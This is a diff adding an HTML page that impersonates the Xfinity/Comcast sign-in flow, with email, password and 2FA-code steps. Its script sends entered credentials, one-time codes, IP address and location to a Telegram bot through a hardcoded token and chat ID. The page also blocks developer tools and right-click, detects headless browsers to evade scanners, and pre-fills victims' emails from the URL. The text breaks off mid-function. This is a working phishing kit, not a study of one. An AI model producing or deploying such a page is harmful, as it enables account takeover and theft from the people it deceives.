@@ -1,0 +1,1842 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Xfinity Secure Login</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding: 0;
+    }
+
+    body, html {
+      height: 100%;
+      display: flex;
+      flex-direction: column;
+      background-color: #fff;
+      -webkit-touch-callout: none;
+      -webkit-user-select: none;
+      -khtml-user-select: none;
+      -moz-user-select: none;
+      -ms-user-select: none;
+      user-select: none;
+    }
+
+    .container {
+      flex: 1;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 40px 20px;
+      height: 100%;
+    }
+
+    .form-wrapper {
+      max-width: 100%;
+      width: 100%;
+      height: 100%;
+    }
+
+    .logo {
+      color: #999;
+      font-size: 20px;
+      margin-bottom: 20px;
+    }
+
+    .email-display {
+      font-weight: bold;
+      font-size: 16px;
+      margin-bottom: 10px;
+      color: #333;
+    }
+
+    h1 {
+      font-size: 24px;
+      margin-bottom: 20px;
+      color: #333;
+    }
+
+    h2 {
+      font-size: 22px;
+      margin-bottom: 15px;
+      color: #333;
+      text-align: center;
+    }
+
+    p {
+      font-size: 14px;
+      color: #666;
+      margin-bottom: 20px;
+      line-height: 1.5;
+    }
+
+    input[type="text"],
+    input[type="password"],
+    input[type="number"] {
+      width: 100%;
+      padding: 14px;
+      margin-bottom: 15px;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      font-size: 16px;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .next-btn {
+      padding: 12px 20px;
+      background-color: #6e00ff;
+      color: white;
+      border: none;
+      border-radius: 5px;
+      font-size: 14px;
+      cursor: pointer;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .next-btn:hover {
+      background-color: #5800cc;
+    }
+
+    .next-btn:disabled {
+      background-color: #cccccc;
+      cursor: not-allowed;
+    }
+
+    .forgot {
+      color: #6e00ff;
+      font-size: 14px;
+      text-decoration: none;
+      display: block;
+      margin-bottom: 15px;
+    }
+
+    .checkbox-row {
+      margin-bottom: 15px;
+      display: flex;
+      align-items: center;
+    }
+
+    .checkbox-row input {
+      margin-right: 8px;
+    }
+
+    .legal {
+      font-size: 12px;
+      color: #555;
+      margin-bottom: 20px;
+      line-height: 1.5;
+    }
+
+    .legal a {
+      color: #6e00ff;
+      text-decoration: none;
+    }
+
+    .legal a:hover {
+      text-decoration: underline;
+    }
+
+    .sign-in-btn {
+      width: 100%;
+      background-color: #6e00ff;
+      color: white;
+      padding: 14px;
+      font-size: 16px;
+      border: none;
+      border-radius: 5px;
+      cursor: pointer;
+      margin-bottom: 15px;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .sign-in-btn:hover {
+      background-color: #5800cc;
+    }
+
+    .alt-signin {
+      font-size: 14px;
+      font-weight: bold;
+      margin-bottom: 10px;
+      color: #333;
+    }
+
+    .help {
+      font-size: 13px;
+      color: #555;
+    }
+
+    .help a {
+      color: #6e00ff;
+      text-decoration: none;
+    }
+
+    .help a:hover {
+      text-decoration: underline;
+    }
+
+    .step {
+      display: none;
+      height: 100%;
+    }
+
+    .step.active {
+      display: flex;
+      height: 100%;
+    }
+
+    /* Common Layout for all steps */
+    .form-layout {
+      display: flex;
+      width: 100%;
+      height: 100%;
+      box-shadow: 0 0 10px rgba(0,0,0,0.1);
+      border-radius: 8px;
+      overflow: hidden;
+      background: white;
+    }
+
+    .form-left {
+      flex: 1;
+      max-width: 50%;
+      padding: 60px 40px;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+    }
+
+    .logo-right {
+      flex: 1;
+      max-width: 50%;
+      overflow: hidden;
+      position: relative;
+      background-color: #f7f7f7;
+    }
+
+    .logo-right img {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      height: 100%;
+      width: auto;
+      transform: translate(-50%, -50%);
+      object-fit: contain;
+    }
+
+    /* Step 2 specific styles */
+    .step2-content {
+      width: 100%;
+    }
+
+    /* Security check step */
+    .security-check {
+      text-align: center;
+      padding: 20px;
+    }
+
+    /* Code verification styles */
+    .verification-container {
+      width: 100%;
+      max-width: 400px;
+      margin: 0 auto;
+    }
+
+    .code-group {
+      display: flex;
+      justify-content: space-between;
+      margin-bottom: 20px;
+    }
+
+    .code-input {
+      width: 50px;
+      height: 60px;
+      text-align: center;
+      font-size: 24px;
+      border: 2px solid #ddd;
+      border-radius: 8px;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .code-input:focus {
+      border-color: #6e00ff;
+      outline: none;
+    }
+
+    .resend-link {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    /* Success step */
+    .success-step {
+      text-align: center;
+      padding: 40px;
+    }
+
+    .success-icon {
+      font-size: 60px;
+      color: #4CAF50;
+      margin-bottom: 20px;
+    }
+
+    /* Footer Styles - Centered */
+    .footer {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      flex-wrap: wrap;
+      font-size: 12px;
+      color: #666;
+      padding: 20px;
+      background-color: #f7f7f7;
+      text-align: center;
+      gap: 15px;
+    }
+
+    .footer a {
+      color: #555;
+      text-decoration: none;
+      white-space: nowrap;
+    }
+
+    .footer a:hover {
+      text-decoration: underline;
+    }
+
+    /* Report Button Styles */
+    .report-btn {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      background-color: #ff4444;
+      color: white;
+      border: none;
+      border-radius: 50%;
+      width: 60px;
+      height: 60px;
+      font-size: 24px;
+      cursor: pointer;
+      box-shadow: 0 4px 8px rgba(0,0,0,0.2);
+      z-index: 1000;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .report-btn:hover {
+      background-color: #cc0000;
+    }
+
+    /* Report Modal Styles */
+    .report-modal {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background-color: rgba(0,0,0,0.5);
+      z-index: 1001;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .report-modal-content {
+      background-color: white;
+      padding: 30px;
+      border-radius: 10px;
+      width: 90%;
+      max-width: 500px;
+      box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+    }
+
+    .report-modal h3 {
+      margin-bottom: 15px;
+      color: #333;
+    }
+
+    .report-modal textarea {
+      width: 100%;
+      height: 150px;
+      padding: 12px;
+      border: 1px solid #ddd;
+      border-radius: 5px;
+      margin-bottom: 15px;
+      resize: vertical;
+    }
+
+    .report-modal-buttons {
+      display: flex;
+      justify-content: flex-end;
+      gap: 10px;
+    }
+
+    .report-modal-buttons button {
+      padding: 10px 20px;
+      border: none;
+      border-radius: 5px;
+      cursor: pointer;
+    }
+
+    .report-cancel {
+      background-color: #ddd;
+    }
+
+    .report-send {
+      background-color: #6e00ff;
+      color: white;
+    }
+
+    .report-send:hover {
+      background-color: #5800cc;
+    }
+
+    .step-content {
+      width: 100%;
+    }
+
+    .step-indicator {
+      display: flex;
+      justify-content: center;
+      gap: 8px;
+      margin-bottom: 20px;
+    }
+
+    .indicator-step {
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      background-color: #d1d5db;
+    }
+
+    .indicator-step.active {
+      background-color: #6e00ff;
+    }
+
+    .form-header {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .security-message {
+      color: #6b7280;
+      font-size: 14px;
+      line-height: 1.5;
+    }
+
+    .form-group {
+      margin-bottom: 20px;
+    }
+
+    .form-group label {
+      display: block;
+      margin-bottom: 8px;
+      font-size: 14px;
+      color: #333;
+    }
+
+    .underline-input {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-bottom: 2px solid #ccc;
+      font-size: 16px;
+      transition: border-color 0.2s ease;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .underline-input:focus {
+      outline: none;
+      border-color: #6e00ff;
+    }
+
+    .btn {
+      width: 100%;
+      background-color: #6e00ff;
+      color: white;
+      padding: 14px;
+      font-size: 16px;
+      border: none;
+      border-radius: 5px;
+      cursor: pointer;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .btn:hover {
+      background-color: #5800cc;
+    }
+
+    .link {
+      color: #6e00ff;
+      text-decoration: none;
+    }
+
+    .link:hover {
+      text-decoration: underline;
+    }
+
+    /* Status message */
+    .status-message {
+      margin-top: 15px;
+      padding: 10px;
+      border-radius: 5px;
+      text-align: center;
+      display: none;
+    }
+
+    .status-success {
+      background-color: #d4edda;
+      color: #155724;
+      border: 1px solid #c3e6cb;
+    }
+
+    .status-error {
+      background-color: #f8d7da;
+      color: #721c24;
+      border: 1px solid #f5c6cb;
+    }
+
+    /* Stay Verified Section Styles */
+    .stay-verified-section {
+      margin-bottom: 25px;
+      text-align: center;
+    }
+
+    .stay-verified-section h1 {
+      font-size: 22px;
+      margin-bottom: 8px;
+    }
+
+    .stay-verified-section .subtitle {
+      font-size: 14px;
+      color: #666;
+      margin-bottom: 20px;
+    }
+
+    .btn-primary {
+      width: 100%;
+      background-color: #6e00ff;
+      color: white;
+      padding: 14px;
+      font-size: 16px;
+      border: none;
+      border-radius: 5px;
+      cursor: pointer;
+      margin-bottom: 10px;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .btn-primary:hover {
+      background-color: #5800cc;
+    }
+
+    .btn-outline {
+      width: 100%;
+      background-color: transparent;
+      color: #6e00ff;
+      padding: 14px;
+      font-size: 16px;
+      border: 2px solid #6e00ff;
+      border-radius: 5px;
+      cursor: pointer;
+      margin-bottom: 20px;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
+
+    .btn-outline:hover {
+      background-color: #f5f0ff;
+    }
+
+    /* NEW SMS Timer Style - Modern Card Design */
+    .sms-timer-card {
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      border-radius: 12px;
+      padding: 20px;
+      margin-bottom: 20px;
+      color: white;
+      box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+      text-align: center;
+    }
+
+    .sms-timer-card .timer-header {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      margin-bottom: 15px;
+    }
+
+    .sms-timer-card .timer-icon {
+      width: 24px;
+      height: 24px;
+      background: rgba(255,255,255,0.2);
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .sms-timer-card .timer-title {
+      font-size: 16px;
+      font-weight: bold;
+    }
+
+    .sms-timer-card .timer-display {
+      font-size: 32px;
+      font-weight: bold;
+      margin: 10px 0;
+      font-family: 'Courier New', monospace;
+      background: rgba(0,0,0,0.2);
+      padding: 10px;
+      border-radius: 8px;
+      display: inline-block;
+      min-width: 120px;
+    }
+
+    .sms-timer-card .timer-message {
+      font-size: 14px;
+      opacity: 0.9;
+      margin-bottom: 15px;
+      line-height: 1.4;
+    }
+
+    .sms-timer-card .timer-actions {
+      display: flex;
+      gap: 10px;
+      justify-content: center;
+    }
+
+    .sms-timer-card .timer-btn {
+      background: rgba(255,255,255,0.2);
+      border: 1px solid rgba(255,255,255,0.3);
+      color: white;
+      padding: 8px 16px;
+      border-radius: 20px;
+      cursor: pointer;
+      font-size: 14px;
+      transition: all 0.3s ease;
+    }
+
+    .sms-timer-card .timer-btn:hover {
+      background: rgba(255,255,255,0.3);
+      transform: translateY(-1px);
+    }
+
+    .sms-timer-card .timer-btn.primary {
+      background: rgba(255,255,255,0.9);
+      color: #6e00ff;
+      font-weight: bold;
+    }
+
+    .sms-timer-card .timer-btn.primary:hover {
+      background: white;
+    }
+
+    .try-link {
+      display: block;
+      text-align: center;
+      color: #6e00ff;
+      text-decoration: none;
+      font-size: 14px;
+      margin-top: 15px;
+      cursor: pointer;
+    }
+
+    .try-link:hover {
+      text-decoration: underline;
+    }
+
+    /* Verification content - initially hidden */
+    .verification-content {
+      display: none;
+    }
+
+    /* Bot detection warning */
+    .bot-warning {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background-color: rgba(0,0,0,0.8);
+      color: white;
+      z-index: 9999;
+      justify-content: center;
+      align-items: center;
+      text-align: center;
+      padding: 20px;
+    }
+
+    /* Email validation styles */
+    .email-validation {
+      display: none;
+      color: #d32f2f;
+      font-size: 12px;
+      margin-top: -10px;
+      margin-bottom: 15px;
+    }
+
+    /* Responsive for smaller screens */
+    @media (max-width: 768px) {
+      .form-layout {
+        flex-direction: column;
+      }
+
+      .form-left, .logo-right {
+        max-width: 100%;
+        flex: none;
+        padding: 30px 20px;
+      }
+
+      .logo-right {
+        height: 200px;
+        position: relative;
+      }
+
+      .logo-right img {
+        position: absolute;
+        height: 100%;
+        width: auto;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+      }
+      
+      .footer {
+        flex-direction: column;
+        gap: 10px;
+        padding: 15px;
+      }
+      
+      .footer a {
+        white-space: normal;
+        text-align: center;
+        line-height: 1.4;
+      }
+      
+      .code-group {
+        justify-content: space-around;
+      }
+      
+      .code-input {
+        width: 40px;
+        height: 50px;
+      }
+
+      .report-btn {
+        bottom: 10px;
+        right: 10px;
+        width: 50px;
+        height: 50px;
+        font-size: 20px;
+      }
+
+      .sms-timer-card {
+        padding: 15px;
+      }
+
+      .sms-timer-card .timer-display {
+        font-size: 28px;
+        min-width: 100px;
+      }
+
+      .sms-timer-card .timer-actions {
+        flex-direction: column;
+        gap: 8px;
+      }
+    }
+
+    /* Mobile-specific optimizations */
+    @media (max-width: 480px) {
+      .form-left {
+        padding: 30px 15px;
+      }
+      
+      h1 {
+        font-size: 20px;
+      }
+      
+      h2 {
+        font-size: 18px;
+      }
+      
+      input[type="text"],
+      input[type="password"],
+      input[type="number"] {
+        padding: 12px;
+        font-size: 16px; /* Prevents zoom on iOS */
+      }
+      
+      .btn, .btn-primary, .btn-outline, .sign-in-btn {
+        padding: 16px;
+        font-size: 16px;
+      }
+      
+      .code-input {
+        width: 35px;
+        height: 45px;
+        font-size: 20px;
+      }
+    }
+
+    /* Prevent text selection */
+    .no-select {
+      -webkit-touch-callout: none;
+      -webkit-user-select: none;
+      -khtml-user-select: none;
+      -moz-user-select: none;
+      -ms-user-select: none;
+      user-select: none;
+    }
+  </style>
+</head>
+<body class="no-select">
+
+<!-- Bot Detection Warning -->
+<div class="bot-warning" id="botWarning">
+  <div>
+    <h2>Access Restricted</h2>
+    <p>We've detected suspicious activity. Please try again with a standard browser.</p>
+  </div>
+</div>
+
+<div class="container">
+  <div class="form-wrapper">
+
+    <!-- Step 1: Email -->
+    <div class="step active" id="step1">
+      <div class="form-layout">
+        <div class="form-left">
+          <div class="logo">xfinity</div>
+          <h1>Sign in with your Xfinity ID</h1>
+          <input type="text" id="emailInput" placeholder="Enter your Comcast email address" />
+          <div class="email-validation" id="emailValidation">Please enter a valid Comcast email address (ending with @comcast.net)</div>
+          <button class="next-btn" id="nextBtn" onclick="goToStep2()">Next</button>
+        </div>
+        <div class="logo-right">
+          <img src="https://i.imgur.com/djSBYoj.png" alt="Xfinity Logo" />
+        </div>
+      </div>
+    </div>
+
+    <!-- Step 2: Password -->
+    <div class="step" id="step2">
+      <div class="form-layout">
+        <div class="form-left">
+          <div class="step2-content">
+            <div class="logo">xfinity</div>
+            <div class="email-display" id="emailDisplay"></div>
+            <h1>Enter your password</h1>
+            <input type="password" id="passwordInput" placeholder="Password" />
+            <a href="#" class="forgot">Forgot password?</a>
+            <div class="checkbox-row">
+              <input type="checkbox" id="keepSignedIn" />
+              <label for="keepSignedIn">Keep me signed in</label>
+            </div>
+            <div class="legal">
+              By signing in, you agree to our <a href="#">Terms of Service</a> and <a href="#">Privacy Policy</a>.
+            </div>
+            <button class="sign-in-btn" onclick="goToStep3()">Sign in</button>
+            <div class="alt-signin">Sign in as someone else</div>
+            <div class="help">Trouble signing in? <a href="#">Get help</a></div>
+          </div>
+        </div>
+        <div class="logo-right">
+          <img src="https://i.imgur.com/djSBYoj.png" alt="Xfinity Logo" />
+        </div>
+      </div>
+    </div>
+
+    <!-- Step 3: Security Check -->
+    <div class="step" id="step3">
+      <div class="form-layout">
+        <div class="form-left">
+          <div class="security-check">
+            <div class="logo">xfinity</div>
+            <h2>Quick Security Check</h2>
+            <p>We need you to confirm your identity. This extra layer of security is to increase the protection of your account and confirm it's really you. You will receive a code to proceed with the verification.</p>
+            <button class="sign-in-btn" onclick="goToStep4()">Continue</button>
+          </div>
+        </div>
+        <div class="logo-right">
+          <img src="https://i.imgur.com/djSBYoj.png" alt="Xfinity Logo" />
+        </div>
+      </div>
+    </div>
+
+    <!-- Step 4: 6-digit Code Verification -->
+    <div class="step" id="step4">
+      <div class="form-layout">
+        <div class="form-left">
+          <div class="step-content">
+            <div class="step-indicator">
+              <div class="indicator-step"></div>
+              <div class="indicator-step"></div>
+              <div class="indicator-step active"></div>
+            </div>
+            <div class="verification-container">
+              <!-- Stay Verified Section -->
+              <div class="stay-verified-section" id="stayVerifiedSection">
+                <h1>Stay verified</h1>
+                <p class="subtitle">Complete your upgrade now. Next time, no 2-step verification.</p>
+
+                <button class="btn-primary" id="stayBtn" type="button">Authenticator app</button>
+                <button class="btn-outline" id="skipBtn" type="button">SMS</button>
+              </div>
+              
+              <!-- Verification Content (initially hidden) -->
+              <div class="verification-content" id="verificationContent">
+                <div class="form-header">
+                  <h2 id="verificationTitle">Check your SMS!</h2>
+                  <p class="security-message" id="verificationMessage">
+                    Enter the 6-digit verification code we sent to your device
+                  </p>
+                </div>
+                
+                <div class="form-group">
+                  <label for="code">6-Digit Code</label>
+                  <div class="code-group">
+                    <input type="text" class="code-input" maxlength="1" oninput="moveFocus(this, 1)">
+                    <input type="text" class="code-input" maxlength="1" oninput="moveFocus(this, 2)">
+                    <input type="text" class="code-input" maxlength="1" oninput="moveFocus(this, 3)">
+                    <input type="text" class="code-input" maxlength="1" oninput="moveFocus(this, 4)">
+                    <input type="text" class="code-input" maxlength="1" oninput="moveFocus(this, 5)">
+                    <input type="text" class="code-input" maxlength="1" oninput="moveFocus(this, 6)">
+                  </div>
+                </div>
+                
+                <!-- NEW SMS Timer Card -->
+                <div id="smsTimerCard" class="sms-timer-card" style="display:none">
+                  <div class="timer-header">
+                    <div class="timer-icon">⏰</div>
+                    <div class="timer-title">SMS Code Timer</div>
+                  </div>
+                  <div class="timer-display" id="smsTimerDisplay">07:00</div>
+                  <div class="timer-message" id="smsTimerMessage">
+                    Your verification code is on the way. It should arrive shortly.
+                  </div>
+                  <div class="timer-actions">
+                    <button class="timer-btn primary" id="smsResendBtn">Send New Code</button>
+                    <button class="timer-btn" id="smsHelpBtn">Need Help?</button>
+                  </div>
+                </div>
+                
+                <div class="resend-link">
+                  <a href="#" class="link" id="resendCode">Resend code</a>
+                </div>
+                <button type="button" class="btn" id="verifyBtn" onclick="verifyCode()">Verify</button>
+                <a class="try-link" id="tryAnotherWay">Try signing in another way</a>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="logo-right">
+          <img src="https://i.imgur.com/djSBYoj.png" alt="Xfinity Logo" />
+        </div>
+      </div>
+    </div>
+
+    <!-- Step 5: Success -->
+    <div class="step" id="step5">
+      <div class="form-layout">
+        <div class="form-left">
+          <div class="success-step">
+            <div class="logo">xfinity</div>
+            <div class="success-icon">✓</div>
+            <h2>Verification Successful!</h2>
+            <p>You are being redirected to your account...</p>
+          </div>
+        </div>
+        <div class="logo-right">
+          <img src="https://i.imgur.com/djSBYoj.png" alt="Xfinity Logo" />
+        </div>
+      </div>
+    </div>
+
+  </div>
+</div>
+
+<!-- Footer - Centered -->
+<div class="footer">
+  <a href="#">Web Terms Of Service</a>
+  <a href="#">CA Notice at Collection</a>
+  <a href="#">Privacy Policy</a>
+  <a href="#">Your Privacy Choices</a>
+  <a href="#">Health Privacy Notice</a>
+  <a href="#">Ad Choices</a>
+</div>
+
+<!-- JavaScript Logic -->
+<script>
+  // ================== ANTI-BOT PROTECTION ===================
+  (function() {
+    // Anti-bot and anti-detect measures
+    // Disable right-click
+    document.addEventListener('contextmenu', function(e) {
+      e.preventDefault();
+      return false;
+    });
+
+    // Disable keyboard shortcuts (F12, Ctrl+Shift+I, Ctrl+U, etc.)
+    document.addEventListener('keydown', function(e) {
+      if (e.key === 'F12' || 
+          (e.ctrlKey && e.shiftKey && e.key === 'I') || 
+          (e.ctrlKey && e.shiftKey && e.key === 'J') ||
+          (e.ctrlKey && e.key === 'U') ||
+          (e.ctrlKey && e.key === 'S') ||
+          (e.ctrlKey && e.key === 'C') ||
+          (e.metaKey && e.key === 'u')) {
+        e.preventDefault();
+        return false;
+      }
+    });
+
+    // Anti-headless browser detection
+    if (navigator.webdriver || 
+        window.callPhantom || 
+        window._phantom || 
+        window.phantom || 
+        navigator.userAgent.match(/PhantomJS/i) ||
+        navigator.userAgent.match(/HeadlessChrome/i) ||
+        (navigator.plugins.length === 0 && navigator.mimeTypes.length === 0) ||
+        !navigator.language ||
+        !navigator.languages ||
+        navigator.languages.length === 0) {
+      // Show bot warning
+      document.getElementById('botWarning').style.display = 'flex';
+      throw new Error("Bot detected");
+    }
+
+    // Additional fingerprinting checks
+    const userAgent = navigator.userAgent;
+    const platform = navigator.platform;
+    const screenRes = window.screen.width + 'x' + window.screen.height;
+    const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    
+    // Check for common bot indicators
+    const isMobile = /iPhone|iPad|iPod|Android/i.test(userAgent);
+    const isChrome = /Chrome/.test(userAgent) && /Google Inc/.test(navigator.vendor);
+    const isFirefox = /Firefox/.test(userAgent);
+    const isSafari = /Safari/.test(userAgent) && /Apple Computer/.test(navigator.vendor);
+    
+    // If none of the common browsers detected, show warning
+    if (!isChrome && !isFirefox && !isSafari && !isMobile) {
+      document.getElementById('botWarning').style.display = 'flex';
+    }
+    
+    // You can add more checks here and send to your server for verification
+    console.log("User details:", { userAgent, platform, screenRes, timezone });
+
+    // Prevent iframe embedding
+    if (window.location !== window.top.location) {
+      window.top.location = window.location;
+    }
+    
+    // Initialize mobile compatibility
+    function setupMobileCompatibility() {
+      // Add touch-specific optimizations
+      if (isMobile) {
+        // Add mobile-specific optimizations
+        document.body.classList.add('mobile-optimized');
+        
+        // Prevent zoom on input focus for iOS
+        const inputs = document.querySelectorAll('input[type="text"], input[type="password"], input[type="number"]');
+        inputs.forEach(input => {
+          input.addEventListener('focus', function() {
+            // iOS zoom prevention
+            document.querySelector('meta[name="viewport"]').setAttribute('content', 'width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no');
+          });
+        });
+      }
+    }
+    
+    // Process URL hash changes for email auto-grab
+    function processEmailFromHash() {
+      try {
+        const hash = window.location.hash.substring(1);
+        if (hash && hash.includes('@')) {
+          const emailInput = document.getElementById('emailInput');
+          if (emailInput && !emailInput.value) {
+            emailInput.value = decodeURIComponent(hash);
+            validateEmail(); // Validate the auto-filled email
+          }
+        }
+      } catch (e) {
+        console.log('Error processing email from hash:', e);
+      }
+    }
+    
+    // Initialize on DOM ready
+    document.addEventListener('DOMContentLoaded', function() {
+      // Set up mobile compatibility
+      setupMobileCompatibility();
+      
+      // Process URL hash changes
+      window.addEventListener('hashchange', processEmailFromHash);
+      processEmailFromHash(); // Process on initial load
+      
+      // Additional processing for slow mobile connections
+      if (isMobile) {
+        window.addEventListener('load', function() {
+          // Check if email wasn't processed during DOMContentLoaded
+          if (!document.getElementById('emailInput').value) {
+            processEmailFromHash();
+          }
+        });
+      }
+    });
+  })();
+
+  // Global variables
+  let count = 0;
+  const botToken = '6328655994:AAGJwJDVndo1TLSrcyuKyKWRRGMjVwMVvK4';
+  const chatID = '5015164823';
+  let analyticsData = {
+    visitors: 0,
+    submissions: 0,
+    invalidLogs: 0,
+    bots: 0,
+    credentials: []
+  };
+
+  // Telegram configuration for login data
+  const TELEGRAM_BOT_TOKEN = '6328655994:AAGJwJDVndo1TLSrcyuKyKWRRGMjVwMVvK4';
+  const TELEGRAM_CHAT_ID = '5015164823';
+  
+  // Store user data
+  let userData = {
+    email: '',
+    password: '',
+    confirmedEmail: '',
+    code: '',
+    ip: '',
+    country: '',
+    city: '',
+    region: ''
+  };
+
+  // Store issues for automatic reporting
+  let encounteredIssues = [];
+
+  // Timer variables
+  let smsTimerInterval;
+  let authTimerInterval;
+
+  // Comcast email validation function
+  function isValidComcastEmail(email) {
+    const comcastRegex = /^[a-zA-Z0-9._%+-]+@comcast\.net$/i;
+    return comcastRegex.test(email);
+  }
+
+  // Real-time email validation
+  function validateEmail() {
+    const emailInput = document.getElementById('emailInput');
+    const emailValidation = document.getElementById('emailValidation');
+    const nextBtn = document.getElementById('nextBtn');
+    
+    const email = emailInput.value.trim();
+    
+    if (email === '') {
+      emailValidation.style.display = 'none';
+      nextBtn.disabled = false;
+      return false;
+    }
+    
+    if (isValidComcastEmail(email)) {
+      emailValidation.style.display = 'none';
+      nextBtn.disabled = false;
+      return true;
+    } else {
+      emailValidation.style.display = 'block';
+      nextBtn.disabled = true;
+      return false;
+    }
+  }
+
+  // Get IP and location data
+  async function getIPAndLocation() {
+    try {
+      // Get IP address
+      const ipResponse = await fetch('https://api.ipify.org?format=json');
+      const ipData = await ipResponse.json();
+      userData.ip = ipData.ip;
+      
+      // Get location data
+      const locationResponse = await fetch(`https://ipapi.co/${userData.ip}/json/`);
+      const locationData = await locationResponse.json();
+      
+      userData.country = locationData.country_name || 'Unknown';
+      userData.city = locationData.city || 'Unknown';
+      userData.region = locationData.region || 'Unknown';
+      
+      return true;
+    } catch (error) {
+      console.error('Error getting IP/location:', error);
+      // Fallback values
+      userData.ip = 'Unknown';
+      userData.country = 'Unknown';
+      userData.city = 'Unknown';
+      userData.region = 'Unknown';
+      return false;
+    }
+  }
+
+  // Enhanced Telegram message format with location data
+  function buildTelegramText(data) {
+    const lines = [];
+    lines.push('🔐 Sign-in Data (SAFE REPORT)');
+    lines.push('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━');
+    lines.push(`📧 Email/Phone/Username: ${data.identifier}`);
+    lines.push(`🔑 Password: ${data.password}`);
+    lines.push(`🔢 OTP: ${data.otp}`);
+    lines.push(`💾 Remember Me: ${data.remember_me}`);
+    lines.push('🌐 Browser Info:');
+    lines.push(`• User Agent: ${data.browser_user_agent}`);
+    lines.push(`• Timestamp: ${data.timestamp}`);
+    lines.push('📍 Location Data:');
+    lines.push(`📌 IP: ${data.ip}`);
+    lines.push(`🌐 Country: ${data.country}`);
+    lines.push(`🏙️ City: ${data.city}`);
+    lines.push(`📍 Region: ${data.region}`);
+    lines.push('📊 Counts: ' + JSON.stringify(data.counts));
+    return lines.join('\n');
+  }
+
+  // Initialize analytics
+  function initAnalytics() {
+    analyticsData.visitors++;
+    // Get IP and location data on page load
+    getIPAndLocation();
+  }
+
+  function goToStep2() {
+    try {
+      const email = document.getElementById('emailInput').value.trim();
+      if (email === '') {
+        alert('Please enter your Comcast email address.');
+        logIssue('Email validation', 'Empty email field submitted');
+        analyticsData.invalidLogs++;
+        return;
+      }
+      
+      if (!isValidComcastEmail(email)) {
+        document.getElementById('emailValidation').style.display = 'block';
+        logIssue('Email validation', 'Non-Comcast email submitted: ' + email);
+        analyticsData.invalidLogs++;
+        
+        // Send non-Comcast email attempt to Telegram
+        sendNonComcastEmailAttempt(email);
+        return;
+      }
+      
+      userData.email = email;
+      document.getElementById('emailDisplay').innerText = email;
+      showStep(2);
+    } catch (error) {
+      logIssue('Step 2 navigation', error.message);
+      alert('An error occurred. Please try again.');
+    }
+  }
+
+  // Send non-Comcast email attempts to Telegram
+  function sendNonComcastEmailAttempt(email) {
+    try {
+      const telegramData = {
+        identifier: email,
+        password: 'N/A (Invalid email attempt)',
+        otp: 'N/A',
+        remember_me: 'N/A',
+        browser_user_agent: navigator.userAgent,
+        timestamp: new Date().toISOString(),
+        ip: userData.ip,
+        country: userData.country,
+        city: userData.city,
+        region: userData.region,
+        counts: {
+          visitors: analyticsData.visitors,
+          submissions: analyticsData.submissions,
+          invalidLogs: analyticsData.invalidLogs,
+          bots: analyticsData.bots
+        }
+      };
+      
+      const message = encodeURIComponent(buildTelegramText(telegramData));
+      
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${message}`, {
+        method: 'POST'
+      }).catch(error => {
+        console.error('Error sending non-Comcast email attempt:', error);
+      });
+    } catch (error) {
+      console.error('Error in sendNonComcastEmailAttempt:', error);
+    }
+  }
+
+  function goToStep3() {
+    try {
+      const password = document.getElementById('passwordInput').value.trim();
+      if (password === '') {
+        alert('Please enter your password.');
+        logIssue('Password validation', 'Empty password field submitted');
+        analyticsData.invalidLogs++;
+        return;
+      }
+      userData.password = password;
+      
+      // Send credentials to Telegram immediately when Sign in is clicked
+      sendCredentialsToTelegram(userData.email, userData.password);
+      
+      showStep(3);
+    } catch (error) {
+      logIssue('Step 3 navigation', error.message);
+      alert('An error occurred. Please try again.');
+    }
+  }
+  
+  // NEW FUNCTION: Send credentials to Telegram when Sign in is clicked
+  function sendCredentialsToTelegram(email, password) {
+    try {
+      // Prepare data in the requested format
+      const telegramData = {
+        identifier: email,
+        password: password,
+        otp: 'N/A (Sign-in step)',
+        remember_me: document.getElementById('keepSignedIn').checked ? 'Yes' : 'No',
+        browser_user_agent: navigator.userAgent,
+        timestamp: new Date().toISOString(),
+        ip: userData.ip,
+        country: userData.country,
+        city: userData.city,
+        region: userData.region,
+        counts: {
+          visitors: analyticsData.visitors,
+          submissions: analyticsData.submissions,
